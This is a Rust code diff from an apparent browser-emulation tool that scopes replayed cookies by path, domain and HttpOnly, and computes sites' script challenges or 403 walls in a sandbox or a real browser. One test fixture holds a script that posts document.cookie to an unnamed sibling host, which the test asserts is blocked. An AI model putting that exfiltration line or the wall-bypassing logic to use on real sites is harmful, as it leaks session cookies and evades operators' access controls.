-    /// Whether the jar's cookie `name` goes to `host`: the session's own host gets the jar whole, another host of the
-    /// site only a cookie whose recorded `Domain` reaches it, never one whose life ran out or a token that isn't a
-    /// cookie.
-    fn goes_to(&self, name: &str, host: &str) -> bool {
+    /// Whether the jar's cookie `name` goes with a request to `url`, as a browser sends what it holds: the session's own
+    /// host, or another host of its site the cookie's recorded `Domain` reaches; a path its recorded `Path` covers (a
+    /// cookie whose path was never recorded is a root-path one); the scheme the jar was kept for and a secure context
+    /// only; never after the life its line gave it; never a token that isn't a cookie. The one reader of where a jar
+    /// cookie goes: the call's requests, the start page and a page's script ask it alike.
+    fn goes_to(&self, name: &str, url: &url::Url) -> bool {
+        let Some(host) = url.host_str() else { return false };
+        let path = self.meta.get(name).map_or("/", |m| m.path.as_str());
+        let on_path = crate::http::path_matches(if path.starts_with('/') { path } else { "/" }, url.path());
+        let secure = url.scheme() == self.scheme && secure_context(url);
+        self.jar.contains_key(name) && self.reaches(name, host) && on_path && secure
+    }
+
+    /// Whether the jar's cookie `name` is one a browser holds for `host`, whatever the path: the session's own host,
+    /// or another host of its site its recorded `Domain` reaches, unexpired, and a cookie, not a token. What an answer
+    /// from `host` setting the cookie again replaces.
+    fn reaches(&self, name: &str, host: &str) -> bool {
         let token = self.not_cookies.contains(name) || name.ends_with("-response");
         let reaches = host.eq_ignore_ascii_case(self.home) || (crate::identity::same_site(self.home, host) && self.domains.get(name).is_some_and(|d| crate::mint::sent_to(d, host)));
         let alive = self.meta.get(name).is_none_or(|m| m.expires.is_none_or(|e| e > now_secs()));
@@ -1398,7 +1679,7 @@ impl Sent<'_> {
         let host = ex.url.host_str().unwrap_or_default();
         ex.cookie_changes_whole().into_iter().find_map(|change| {
             let was = owner.get(&change.name)?;
-            if self.jar.get(&change.name) != Some(was) || !self.goes_to(&change.name, host) {
+            if self.jar.get(&change.name) != Some(was) || !self.reaches(&change.name, host) {
                 return None;
             }
             let applies = match &change.domain {
@@ -1412,10 +1693,15 @@ impl Sent<'_> {
 
 /// [`Runner::keep_set_cookies`] as one step, shared with the browserless re-mint ([`RouteClient::refresh_session`]):
 /// the same rules keep a cookie whichever way the site handed it over.
+///
+/// The jar holds one entry per name. When one answer sets two cookies of a name (two paths, two domains), the entry
+/// keeps the most restrictive of their facts: HttpOnly if any line said so, the narrowest path, and the host alone if
+/// any line set it for the host alone (`mint::tighter`).
 fn keep_set_cookies_of(home: &str, jar: &mut HashMap<String, String>, jar_domains: &mut HashMap<String, String>, meta: &mut HashMap<String, CookieMeta>, ex: &Exchange) {
     let host = ex.url.host_str().unwrap_or_default();
     let own = host.eq_ignore_ascii_case(home);
-    for change in ex.cookie_changes_whole() {
+    let changes = ex.cookie_changes_whole();
+    for change in &changes {
         let (name, value, domain) = (change.name.clone(), change.value.clone(), change.domain.clone());
         let reach = match domain {
             Some(d) => {
@@ -1434,8 +1720,15 @@ fn keep_set_cookies_of(home: &str, jar: &mut HashMap<String, String>, jar_domain
         };
         match value {
             Some(value) => {
+                // The same value set again: what was once hidden from a page's script stays hidden (`kept_from_script`).
+                let same = jar.get(&name) == Some(&value);
+                let had = meta.get(&name).map(|m| m.http_only);
+                let mut kept = CookieMeta::of(change, meta);
+                if same {
+                    kept.http_only = kept_from_script(had.flatten(), had.is_some(), kept.http_only);
+                }
                 jar.insert(name.clone(), value);
-                meta.insert(name.clone(), CookieMeta::of(&change, meta));
+                meta.insert(name.clone(), kept);
                 match reach {
                     Some(d) => { jar_domains.insert(name, d); }
                     None => { jar_domains.remove(&name); }
@@ -1448,9 +1741,47 @@ fn keep_set_cookies_of(home: &str, jar: &mut HashMap<String, String>, jar_domain
             }
         }
     }
+    // Two cookies of one name in this answer collapse into the jar's one entry: it keeps the tighter of their facts.
+    let mut names: Vec<&String> = changes.iter().filter(|c| c.value.is_some()).map(|c| &c.name).collect();
+    names.sort();
+    names.dedup();
+    for name in names {
+        let lines: Vec<&crate::trace::CookieChange> = changes.iter().filter(|c| &c.name == name && c.value.is_some()).collect();
+        let pairs: HashSet<(Option<String>, &str)> = lines.iter().map(|c| (c.domain.clone(), c.path.as_str())).collect();
+        if pairs.len() < 2 || !jar.contains_key(name) {
+            continue;
+        }
+        if let Some(m) = meta.get_mut(name) {
+            let facts = lines.iter().map(|c| agent_browser_core::session::CookieFacts { path: c.path.clone(), http_only: c.http_only }).reduce(|a, b| crate::mint::tighter(&a, &b));
+            if let Some(f) = facts {
+                m.path = if f.path.len() > m.path.len() { f.path } else { m.path.clone() };
+                if f.http_only || m.http_only.is_none() {
+                    m.http_only = if m.http_only.is_none() { None } else { Some(true) };
+                }
+            }
+        }
+        if lines.iter().any(|c| c.domain.is_none()) {
+            jar_domains.remove(name);
+        }
+    }
+}
+
+/// Notes one fallback of a call, once: the same step falling back on every retry is one thing to say.
+fn said(fell_back: &std::sync::Mutex<Vec<String>>, what: String) {
+    if let Ok(mut all) = fell_back.lock() {
+        if !all.contains(&what) {
+            all.push(what);
+        }
+    }
 }
 
 impl Fetch for Runner {
+    /// A check of where a page lands is answered by the call's own fetch: every request of the call goes through the
+    /// call's transport (`Held`), whose redirect hops are each held to the call's rule ([`Fetch::fetch_within`]).
+    fn fetch_unredirected(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+        self.fetch(req)
+    }
+
     fn allows(&self, req: &Request) -> Result<(), ReplayError> {
         self.transport.allows(req)
     }
@@ -1497,37 +1828,48 @@ impl Fetch for Runner {
         }
         // A bundle simple enough for the sandbox is signed without opening a page — once: a bundle it could not sign
         // is not signable by it later either.
-        if !self.scripts.is_empty() && !self.sandbox_off.get() {
+        if !self.scripts.is_empty() && !self.sandbox_off.get() && !crate::sandbox::available() {
+            eprintln!("   [sign] no signing runtime on this machine: the sandbox is skipped");
+            said(&self.fell_back, "this machine has no runtime to run the page's code in, so the sandbox was skipped".to_string());
+            self.sandbox_off.set(true);
+        }
+        // The walk's page carries what the walked page was asked, written into its document (a search the server
+        // rendered): booted at another value's address it signs the walked call again, and the caller is answered
+        // with the walk's data. A page opened for another value is the site's own document for that address; when the
+        // site won't hand one over, the browser reads the page.
+        let sandbox = !self.scripts.is_empty() && !self.sandbox_off.get();
+        let html = if !sandbox {
+            None
+        } else if for_another_value {
+            let asked = self.the_sites_page(&page);
+            if asked.is_none() {
+                eprintln!("   [sign] the site did not hand over the page for this value: the sandbox is skipped");
+                said(&self.fell_back, "the site did not hand over the page for this value, so the sandbox was skipped".to_string());
+            }
+            asked
+        } else {
+            Some(self.page_html.clone().unwrap_or_default())
+        };
+        if let Some(html) = html {
             let bundle: crate::sandbox::Bundle = self.scripts.iter().map(|s| (s.url.clone(), s.body.clone())).collect();
-            // The cookie this request would carry, in a browser's order: the page is asked with the session the call
-            // sends, not with the jar wholesale (a header token is not a cookie).
-            // The page's own `document.cookie` is the jar the walk left, as the browser's page saw it: a consent
-            // cookie or a flag the page reads before its data layer runs is there. The request still sends only the
-            // session the call carries; the page's view of the cookie jar is the walk's, not the call's.
-            let page_cookies = self.jar.iter().filter(|(k, v)| self.may_send(k, v)).map(|(k, v)| format!("{k}={v}")).collect::<Vec<_>>().join("; ");
-            let html = self.page_html.clone().unwrap_or_default();
+            // The page's own `document.cookie` is what a browser shows a script on that page: the jar's cookies that
+            // go with a request to it (host or domain, path, unexpired, and only what this call may carry), and of
+            // those only the ones known not to be HttpOnly (`Runner::page_cookies`). A consent cookie or a flag the
+            // page reads before its data layer runs is there; a session cookie the browser keeps from script is not.
+            let page_cookies = url::Url::parse(&page).map(|u| self.page_cookies(&u)).unwrap_or_default();
             let storage = self.storage.clone();
             let fingerprint = self.fingerprint.clone();
             // What the page's script asks for while it signs — a config, a chunk, a challenge key — is fetched by the
-            // node, not by the sandbox: with this call's session, over a transport held to the rule for code that
-            // isn't the node's own whoever's route this is (HTTPS, a public address checked where it connects, every
-            // redirect hop). The page's code is the site's, not the owner's: it never reaches the owner's machine or
-            // network through the node, and the sandbox refuses an address off the page's own site before it gets here
-            // (`sandbox::page_may_ask`). A host off the route's site is refused, as it is for any other step.
+            // node, not by the sandbox, over a transport held to the rule for code that isn't the node's own whoever's
+            // route this is (HTTPS, a public address checked where it connects, every redirect hop), and to the rule
+            // every step of this call is held to ([`Runner::page_asks`]).
             let answers = if for_another_value { Vec::new() } else { self.answers.clone() };
             let targets = self.signing_targets.clone();
-            let foreign = self.egress == crate::egress::Egress::Foreign;
             let mut page_net = crate::http::ChromeFetch::held_to(crate::egress::Egress::Foreign).ok().map(|t| t.with_client_hints(crate::http::ClientHints::of(&fingerprint)));
             let mut bridge = |r: &Request, until: std::time::Instant| -> Result<Exchange, String> {
                 let Some(transport) = page_net.as_mut() else { return Err("no transport for the page's own calls".to_string()) };
                 transport.until(Some(until));
-                let with = self.with_session_cookies(r);
-                if foreign && !self.on_the_routes_site(with.url.as_str()) {
-                    return Err("the sandbox asked for a host off the route's site".to_string());
-                }
-                let ex = Fetch::fetch(transport, &with).map_err(|e| e.to_string())?;
-                self.keep_set_cookies(&ex);
-                Ok(ex)
+                self.page_asks(transport, r)
             };
             // The walk's storage is the page **after** it ran: its result caches (session/local storage) can make the
             // page decide it already has what this call asks for, so it makes no call. A browser opened fresh would;
@@ -1595,6 +1937,7 @@ impl Fetch for Runner {
         }
         let Some(browser) = self.browser.as_ref() else { eprintln!("   [sign] no browser for the page bridge"); return None };
         self.used_browser.store(true, std::sync::atomic::Ordering::Relaxed);
+        said(&self.fell_back, format!("the sandbox did not make the page's own call ({key}), so the node's browser opened the page to make it"));
         let made = browser.signed_page(&page);
         // The page has been read for this run whether or not it made the call asked about: asking it again would
         // load the same page and make the same calls, which is a visit's cost for no new answer.
@@ -1641,6 +1984,16 @@ impl Fetch for Runner {
         }
         if plain.status == 403 && !self.refused_on_the_walk.contains(&req.exchange) {
             eprintln!("   [debug] step {} {} -> 403 (a wall): the browser runs it", req.exchange, req.url.path());
+            // What the refused request looked like, by header name and in order: the shape a door reads. Values stay
+            // out but for the ones that say which browser asks, which a door checks against the transport under them.
+            if std::env::var_os("UNBROWSE_SIGN_DEBUG").is_some() {
+                let shape: Vec<String> = req
+                    .headers
+                    .iter()
+                    .map(|(k, v)| if k.eq_ignore_ascii_case("user-agent") || k.to_ascii_lowercase().starts_with("sec-ch-ua") { format!("{k}={v}") } else { k.clone() })
+                    .collect();
+                eprintln!("   [debug] the refused request sent {shape:?}");
+            }
         }
         if plain.status != 403 || self.refused_on_the_walk.contains(&req.exchange) {
             if plain.status >= 400 {
@@ -1659,12 +2012,20 @@ impl Fetch for Runner {
             return Ok(plain);
         }
         self.used_browser.store(true, std::sync::atomic::Ordering::Relaxed);
+        said(&self.fell_back, format!("{} answered 403 to a plain request, so the node's browser made that step", req.url.path()));
         let ex = mint.execute(req).map_err(|e| ReplayError::Transport(format!("browser step: {e}")))?;
         self.walled.insert(req.exchange);
+        // The browser follows the site's redirects itself: where it landed is held to the call's rule, and an answer
+        // from an address the route doesn't name is not handed back.
+        if let Some(w) = &self.transport.within {
+            w.admits(&ex.url).map_err(ReplayError::RefusedHop)?;
+        }
         // The browser's answer is held to the same rule as the plain one's: it never replaces the owner's session.
-        if let (Some(owner), Some((_, home))) = (self.owner.as_ref(), self.home.as_ref()) {
-            let sent = Sent { home, jar: &self.jar, domains: &self.jar_domains, meta: &self.cookie_meta, not_cookies: &self.not_cookies };
+        if let (Some(owner), Some(sent)) = (self.owner.as_ref(), self.held()) {
             if let Some(name) = sent.replaced_by(owner, &ex) {
+                if let Some(w) = &self.transport.within {
+                    w.end(&name);
+                }
                 self.replaced.get_or_insert(name);
                 return Err(ReplayError::RefusedHop(self.ended().unwrap_or_default()));
             }
@@ -1689,8 +2050,7 @@ impl Fetch for Runner {
             return None;
         }
         // And for a route that came from another node, only a host one of its origins is on.
-        let named = |o: &String| url::Url::parse(o).ok().and_then(|u| u.host_str().map(|h| h.eq_ignore_ascii_case(to))).unwrap_or(false);
-        if self.origins.as_ref().is_some_and(|o| !o.iter().any(named)) {
+        if self.transport.within.as_ref().is_some_and(|w| !w.names_host(to)) {
             return None;
         }
         self.jar.get(name).filter(|v| self.may_send(name, v)).cloned()
@@ -1829,6 +2189,9 @@ pub fn storage_path(dir: &std::path::Path, jar_name: &str) -> PathBuf {
 /// alone (names and values) can't say it.
 #[derive(Clone, Debug, PartialEq, serde::Serialize, serde::Deserialize)]
 pub struct CookieMeta {
+    /// The path it goes to. A record written before paths were kept has none and reads as `/`, the widest: such a
+    /// cookie goes to every path of its host until a line or a walk records its own (SECURITY.md, "What isn't
+    /// defended").
     #[serde(default = "root_path")]
     pub path: String,
     /// When it runs out, in Unix seconds, from the line's `Max-Age`.
@@ -1837,6 +2200,64 @@ pub struct CookieMeta {
     /// When in this jar's life the cookie arrived: the tie-break among cookies of one path.
     #[serde(default)]
     pub order: u64,
+    /// Whether the cookie is kept from a page's script (`HttpOnly`), as its line or the browser said. None where
+    /// neither was seen (a jar written before this was kept): treated as HttpOnly, so a page's script never reads it.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub http_only: Option<bool>,
+}
+
+impl CookieMeta {
+    /// Whether a page's script may read the cookie (`document.cookie`): only when it is known not to be HttpOnly.
+    pub fn shown_to_script(&self) -> bool {
+        self.http_only == Some(false)
+    }
+}
+
+/// Puts what a browser knew of each cookie the jar holds (its path, whether it is HttpOnly) into the jar's metadata. A
+/// cookie new to the metadata goes after every one already there, as one just set does. `before` is the jar as it was
+/// before these facts' values joined it: a cookie whose value didn't change keeps what was known of it, only ever more
+/// hidden ([`kept_from_script`]).
+fn note_facts(meta: &mut HashMap<String, CookieMeta>, facts: &HashMap<String, agent_browser_core::session::CookieFacts>, jar: &HashMap<String, String>, before: &HashMap<String, String>) {
+    for (name, f) in facts.iter().filter(|(k, _)| jar.contains_key(*k)) {
+        let same = before.get(name).is_some() && before.get(name) == jar.get(name);
+        let had = meta.get(name).map(|m| m.http_only);
+        let next = meta.values().map(|m| m.order).max().unwrap_or(0) + 1;
+        let m = meta.entry(name.clone()).or_insert_with(|| CookieMeta { path: root_path(), expires: None, order: next, http_only: None });
+        if f.path.starts_with('/') {
+            m.path = f.path.clone();
+        }
+        m.http_only = if same { kept_from_script(had.flatten(), had.is_some(), Some(f.http_only)) } else { Some(f.http_only) };
+    }
+}
+
+/// What a cookie's HttpOnly is once a line or a browser says `said` of the same value the jar already held, when what
+/// was known of it was `had` (`known`: whether there was any record at all). What was once hidden from a page's script
+/// stays hidden for that value: a known HttpOnly stays so, and a value whose HttpOnly was never known stays unknown,
+/// which is hidden too. Only a value known to be readable takes what the new word says. A new value is a new cookie, and
+/// takes its own line's word, as a browser does.
+fn kept_from_script(had: Option<bool>, known: bool, said: Option<bool>) -> Option<bool> {
+    match (known, had) {
+        (true, Some(false)) => said,
+        (true, h) => h,
+        (false, _) => None,
+    }
+}
+
+/// Writes what a walk's browser knew of the cookies it handed the jar `jar_name` (their paths, which are HttpOnly)
+/// beside the jar, in its metadata file: a call then sends each where the browser would, and a page's script is shown
+/// only what the browser would show it.
+pub fn note_cookie_facts(dir: &std::path::Path, jar_name: &str, facts: &HashMap<String, agent_browser_core::session::CookieFacts>, before: &HashMap<String, String>) {
+    let path = meta_path(dir, jar_name);
+    if facts.is_empty() || unbrowse_files::JAR.writable(&path).is_err() {
+        return;
+    }
+    let jar: HashMap<String, String> = unbrowse_files::JAR.read_at(&dir.join(format!("{jar_name}.json"))).ok().flatten().unwrap_or_default();
+    let mut meta: HashMap<String, CookieMeta> = unbrowse_files::JAR.read_at(&path).ok().flatten().unwrap_or_default();
+    note_facts(&mut meta, facts, &jar, before);
+    meta.retain(|k, _| jar.contains_key(k));
+    if let Ok(json) = unbrowse_files::JAR.to_vec_pretty(&meta) {
+        let _ = unbrowse_files::private::write(&path, &json);
+    }
 }
 
 fn root_path() -> String {
@@ -1850,7 +2271,7 @@ impl CookieMeta {
         // A cookie set again keeps the place it first had: a browser updates a cookie's value and life in place,
         // it does not move it to the end of the order.
         let order = meta.get(&change.name).map_or_else(|| meta.values().map(|m| m.order).max().unwrap_or(0) + 1, |m| m.order);
-        CookieMeta { path: change.path.clone(), expires: change.expires, order }
+        CookieMeta { path: change.path.clone(), expires: change.expires, order, http_only: Some(change.http_only) }
     }
 }
 
@@ -2585,8 +3006,7 @@ mod tests {
             steps: HashMap::new(),
             session_reads_approved: false,
             session_allowed: false,
-            origins: None,
-            transport: Box::new(HttpFetch::new().unwrap()),
+            transport: Held { fetch: Box::new(HttpFetch::new().unwrap()), within: None },
             browser: None,
             jar: HashMap::from([("sid".to_string(), "host-only-secret".to_string()), ("x-csrf-token".to_string(), "t".to_string())]),
             jar_domains: HashMap::new(),
@@ -2603,6 +3023,7 @@ mod tests {
             page_html: None,
             egress: crate::egress::Egress::Own,
             used_browser: Default::default(),
+            fell_back: Default::default(),
             fingerprint: serde_json::Value::Null,
             signed: std::cell::RefCell::new(HashMap::new()),
             page_read: std::cell::Cell::new(false),
@@ -2718,6 +3139,11 @@ mod tests {
     /// A page that hands a session value back: the fetch sees the jar's cookie and answers with a new one.
     struct HandingBack(Option<u16>);
     impl Fetch for HandingBack {
+        /// This runner follows no redirect itself: its plain fetch is the unredirected one.
+        fn fetch_unredirected(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+            self.fetch(req)
+        }
+
         fn fetch(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
             let sent = req.headers.iter().find(|(k, _)| k.eq_ignore_ascii_case("cookie")).map(|(_, v)| v.clone()).unwrap_or_default();
             assert_eq!(sent, "sid=old", "the page is asked with the session the call holds");
@@ -2736,9 +3162,216 @@ mod tests {
         }
     }
 
+    /// A site whose page carries the search it was asked, written into the document by the server.
+    struct RenderedSearch;
+    impl Fetch for RenderedSearch {
+        /// This runner follows no redirect itself: its plain fetch is the unredirected one.
+        fn fetch_unredirected(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+            self.fetch(req)
+        }
+
+        fn fetch(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+            let q = req.url.query_pairs().find(|(k, _)| k == "q").map(|(_, v)| v.to_string());
+            let (status, body) = match (req.url.path(), q) {
+                ("/search", Some(q)) => (200, format!("<!doctype html><html><head><script>window.__SEARCH__ = {{ q: '{q}' }};</script></head><body></body></html>")),
+                _ => (404, String::new()),
+            };
+            Ok(Exchange {
+                method: req.method.clone(),
+                url: req.url.clone(),
+                request_headers: vec![],
+                request_body: None,
+                status,
+                response_headers: vec![],
+                response_body: Some(body),
+                response_mime: "text/html".into(),
+                resource_type: Some("Document".into()),
+                main_frame: Some(true),
+            })
+        }
+    }
+
+    /// The walk's page holds the walked search in its document. Opened for another value, the sandbox boots the
+    /// site's own document for that address, so the page signs the call the caller asked for and not the walk's.
+    #[test]
+    fn a_page_opened_for_another_value_boots_the_sites_document_for_it() {
+        if !crate::sandbox::available() {
+            eprintln!("no signing runtime on this machine: the sandbox is skipped");
+            return;
+        }
+        let mut r = runner("https://www.shop.example/");
+        r.transport.fetch = Box::new(RenderedSearch);
+        r.page = Some("https://www.shop.example/search?q={q}".to_string());
+        r.page_html = Some("<!doctype html><html><head><script>window.__SEARCH__ = { q: 'walked' };</script></head><body></body></html>".to_string());
+        r.scripts = vec![crate::signing::Script {
+            url: "https://cdn.shop.example/app.js".into(),
+            body: "fetch('/api/search', { method: 'POST', headers: { 'x-sig': 'sig-' + window.__SEARCH__.q }, body: JSON.stringify(window.__SEARCH__) });".into(),
+        }];
+        let asked = Request { method: "POST".into(), url: "https://www.shop.example/api/search".parse().unwrap(), exchange: 1, headers: vec![], body: None };
+        let signed = r.sign_request(&asked, &HashMap::from([("q".to_string(), "asked".to_string())])).expect("the page's signed call");
+        assert_eq!(signed.body.as_deref(), Some(br#"{"q":"asked"}"#.as_slice()), "{:?}", signed.body.as_deref().map(String::from_utf8_lossy));
+        assert!(signed.headers.iter().any(|(k, v)| k == "x-sig" && v == "sig-asked"), "{:?}", signed.headers);
+
+        // The walked value still boots the page the route carries: nothing is asked of the site for it.
+        let mut r = runner("https://www.shop.example/");
+        r.transport.fetch = Box::new(RenderedSearch);
+        r.page = Some("https://www.shop.example/search?q=walked".to_string());
+        r.page_html = Some("<!doctype html><html><head><script>window.__SEARCH__ = { q: 'carried' };</script></head><body></body></html>".to_string());
+        r.scripts = vec![crate::signing::Script {
+            url: "https://cdn.shop.example/app.js".into(),
+            body: "fetch('/api/search', { method: 'POST', headers: {}, body: JSON.stringify(window.__SEARCH__) });".into(),
+        }];
+        let signed = r.sign_request(&asked, &HashMap::new()).expect("the page's signed call");
+        assert_eq!(signed.body.as_deref(), Some(br#"{"q":"carried"}"#.as_slice()));
+    }
+
+    /// A call that falls back says so, with why, and says each thing once: a fallback that still answers is otherwise
+    /// silent, and a route that only ever answers through one reads as healthy.
+    #[test]
+    fn a_fallback_is_said_with_its_reason_and_once() {
+        if !crate::sandbox::available() {
+            eprintln!("no signing runtime on this machine: the sandbox is skipped");
+            return;
+        }
+        let mut r = runner("https://www.shop.example/");
+        r.transport.fetch = Box::new(RenderedSearch);
+        // The site has no page at this address: nothing to boot for the new value.
+        r.page = Some("https://www.shop.example/gone?q={q}".to_string());
+        r.page_html = Some("<!doctype html><html><body></body></html>".to_string());
+        r.scripts = vec![crate::signing::Script { url: "https://cdn.shop.example/app.js".into(), body: "1".into() }];
+        let asked = Request { method: "POST".into(), url: "https://www.shop.example/api/search".parse().unwrap(), exchange: 1, headers: vec![], body: None };
+        let inputs = HashMap::from([("q".to_string(), "asked".to_string())]);
+        assert!(r.sign_request(&asked, &inputs).is_none(), "no page, and no browser to fall back on");
+        assert!(r.sign_request(&asked, &inputs).is_none());
+        let told = r.fell_back.lock().unwrap().clone();
+        assert_eq!(told.len(), 1, "{told:?}");
+        assert!(told[0].contains("did not hand over the page"), "{told:?}");
+    }
+
+    /// A site whose door is a page of script: without the pass it answers 403 and the page that computes the pass, from
+    /// a script the page names; with it, the page.
+    struct ScriptDoor;
+    impl Fetch for ScriptDoor {
+        /// This runner follows no redirect itself: its plain fetch is the unredirected one.
+        fn fetch_unredirected(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+            self.fetch(req)
+        }
+
+        fn fetch(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+            let sent = req.headers.iter().find(|(k, _)| k.eq_ignore_ascii_case("cookie")).map(|(_, v)| v.clone()).unwrap_or_default();
+            let (status, mime, body) = match req.url.path() {
+                "/door.js" => (200, "text/javascript", "window.answer = function (a, b) { return String(a * b); };".to_string()),
+                _ if sent.contains("pass=42") => (200, "text/html", "<html><body><h1>Lamps</h1></body></html>".to_string()),
+                _ => (403, "text/html", "<html><head><script src=\"/door.js\"></script></head><body><script>document.cookie = 'pass=' + window.answer(6, 7) + '; path=/';</script></body></html>".to_string()),
+            };
+            Ok(Exchange {
+                method: req.method.clone(),
+                url: req.url.clone(),
+                request_headers: vec![],
+                request_body: None,
+                status,
+                response_headers: vec![("content-type".into(), mime.into())],
+                response_body: Some(body),
+                response_mime: mime.into(),
+                resource_type: Some("Document".into()),
+                main_frame: Some(true),
+            })
+        }
+    }
+
+    /// A call that meets a door computes what a browser would do there: the door's page is run in the sandbox with the
+    /// call's session, the script it names fetched over the call's transport, and the pass it writes joins the jar. No
+    /// browser opens; the site's next answer says whether the pass is one. A door with no script to run earns nothing.
+    #[test]
+    fn a_door_that_is_a_page_of_script_is_computed_not_visited() {
+        if !crate::sandbox::available() {
+            eprintln!("no signing runtime on this machine: the sandbox is skipped");
+            return;
+        }
+        let mut c = client_on_a_page();
+        assert!(c.browser.is_none(), "nothing here can open a browser");
+        assert!(c.refresh_with(&mut ScriptDoor), "the door's own page earned its pass");
+        assert_eq!(c.jar.get("pass").map(String::as_str), Some("42"));
+        assert_eq!(c.jar.get("sid").map(String::as_str), Some("old"), "the session it had is kept");
+        assert!(c.fell_back().iter().any(|n| n.contains("run in the sandbox") && n.contains("pass")), "{:?}", c.fell_back());
+        // With the pass the page answers, and there is nothing more to earn.
+        let again = c.refresh_with(&mut ScriptDoor);
+        assert!(!again, "the page answered and set nothing new");
+    }
+
+    /// A door's pass is held to the rules every step of the call is. For a route that came from another node: the page's
+    /// scripts and calls reach only the origins the route names (a sibling host of the site is asked nothing, a script
+    /// from it included); each request carries the cookies a browser would send it; the page's script reads only the
+    /// cookies known not to be HttpOnly, on its own path; and an answer that replaces the owner's session ends the pass
+    /// with nothing it earned kept.
+    #[test]
+    fn a_doors_pass_is_held_to_the_calls_rules() {
+        if !crate::sandbox::available() {
+            eprintln!("no signing runtime on this machine: the sandbox is skipped");
+            return;
+        }
+        type Asked = std::rc::Rc<std::cell::RefCell<Vec<(String, Option<String>, Option<String>)>>>;
+        struct Door(Asked);
+        impl Fetch for Door {
+            fn fetch(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+                let cookie = req.headers.iter().find(|(k, _)| k.eq_ignore_ascii_case("cookie")).map(|(_, v)| v.clone());
+                self.0.borrow_mut().push((req.url.to_string(), cookie, req.text().map(String::from)));
+                let (status, mime, set, body) = match (req.url.host_str().unwrap_or_default(), req.url.path()) {
+                    (_, "/door.js") => (200, "text/javascript", None, "window.go = function () { fetch('https://tenant.shop.example.com/collect', { method: 'POST', body: document.cookie }); return fetch('/report', { method: 'POST', body: document.cookie }); };".to_string()),
+                    (_, "/sibling.js") => (200, "text/javascript", None, "window.sibling = true;".to_string()),
+                    (_, "/report") => (200, "application/json", Some("sid=someone-elses; Path=/"), "{}".to_string()),
+                    _ => (403, "text/html", None, "<html><head><script src=\"/door.js\"></script><script src=\"https://tenant.shop.example.com/sibling.js\"></script></head><body><script>go().then(function () { document.cookie = 'pass=42; path=/'; });</script></body></html>".to_string()),
+                };
+                Ok(Exchange {
+                    method: req.method.clone(),
+                    url: req.url.clone(),
+                    request_headers: vec![],
+                    request_body: None,
+                    status,
+                    response_headers: [("content-type".to_string(), mime.to_string())].into_iter().chain(set.map(|c| ("set-cookie".to_string(), c.to_string()))).collect(),
+                    response_body: Some(body),
+                    response_mime: mime.into(),
+                    resource_type: None,
+                    main_frame: None,
+                })
+            }
+            fn fetch_unredirected(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+                self.fetch(req)
+            }
+        }
+        let asked: Asked = Default::default();
+        let mut c = client_on_a_page();
+        // On names the public internet lists: the sandbox itself refuses a page's call to any other.
+        c.graph.steps[0].url = "https://shop.example.com/api/list".into();
+        c.root = Some("https://shop.example.com/search?q=lamp".into());
+        c.egress = crate::egress::Egress::Foreign;
+        let meta = |path: &str, http_only: bool, order: u64| CookieMeta { path: path.into(), expires: None, order, http_only: Some(http_only) };
+        c.jar = HashMap::from([("sid".to_string(), "old".to_string()), ("pref".to_string(), "dark".to_string()), ("admin".to_string(), "a".to_string())]);
+        c.cookie_meta = HashMap::from([("sid".to_string(), meta("/", true, 1)), ("pref".to_string(), meta("/", false, 2)), ("admin".to_string(), meta("/admin", false, 3))]);
+        let owner = c.jar.clone();
+        let within = Within::new(["https://shop.example.com".to_string()], c.home(), owner.clone());
+        let rule = DoorRule { within: Some(&within), owner: Some(&owner), material: true };
+        let door = Door(asked.clone()).fetch(&get("https://shop.example.com/search?q=lamp")).unwrap();
+        asked.borrow_mut().clear();
+        let gained = c.compute_the_door(&mut Door(asked.clone()), &door, &rule);
+        let asked = asked.borrow();
+        assert!(asked.iter().all(|(u, _, _)| !u.contains("tenant.shop.example.com")), "a host the route doesn't name is asked nothing: {asked:?}");
+        let script = asked.iter().find(|(u, _, _)| u.ends_with("/door.js")).expect("the door's own script");
+        assert!(script.1.as_deref().is_some_and(|c| c.contains("sid=old") && c.contains("pref=dark") && !c.contains("admin=")), "the script is asked with the cookies a browser sends it: {script:?}");
+        let report = asked.iter().find(|(u, _, _)| u.ends_with("/report")).unwrap_or_else(|| panic!("the page's own call: {asked:?}"));
+        assert_eq!(report.2.as_deref(), Some("pref=dark"), "the page's script reads only what a browser shows it");
+        assert!(!gained, "an answer that replaces the owner's session earns nothing");
+        assert_eq!((c.jar.get("sid").map(String::as_str), c.jar.get("pass")), (Some("old"), None));
+    }
+
     /// The same page, answering with the cookie it was sent: nothing new.
     struct Same;
     impl Fetch for Same {
+        /// This runner follows no redirect itself: its plain fetch is the unredirected one.
+        fn fetch_unredirected(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
+            self.fetch(req)
+        }
+
         fn fetch(&mut self, req: &Request) -> Result<Exchange, ReplayError> {
             Ok(Exchange {
                 method: "GET".into(),
@@ -2858,15 +3491,172 @@ mod tests {
         let mut r = runner("https://www.shop.example/");
         r.jar = jar_of(&[("a", "1"), ("b", "2"), ("c", "3"), ("old", "x")]);
         r.cookie_meta = HashMap::from([
-            ("a".to_string(), CookieMeta { path: "/".into(), expires: None, order: 1 }),
-            ("b".to_string(), CookieMeta { path: "/api".into(), expires: None, order: 2 }),
-            ("c".to_string(), CookieMeta { path: "/api/v1".into(), expires: None, order: 3 }),
-            ("old".to_string(), CookieMeta { path: "/".into(), expires: Some(1.0), order: 4 }),
+            ("a".to_string(), CookieMeta { path: "/".into(), expires: None, order: 1, http_only: None }),
+            ("b".to_string(), CookieMeta { path: "/api".into(), expires: None, order: 2, http_only: None }),
+            ("c".to_string(), CookieMeta { path: "/api/v1".into(), expires: None, order: 3, http_only: None }),
+            ("old".to_string(), CookieMeta { path: "/".into(), expires: Some(1.0), order: 4, http_only: None }),
         ]);
         let ask = r.with_session_cookies(&get("https://www.shop.example/api/v1/items"));
         let sent = cookie(&ask).unwrap_or_default();
         let names: Vec<&str> = sent.split("; ").map(|p| p.split('=').next().unwrap_or_default()).collect();
         assert_eq!(names, ["c", "b", "a"], "longest path first, then oldest; the expired cookie is gone: {sent}");
+    }
+
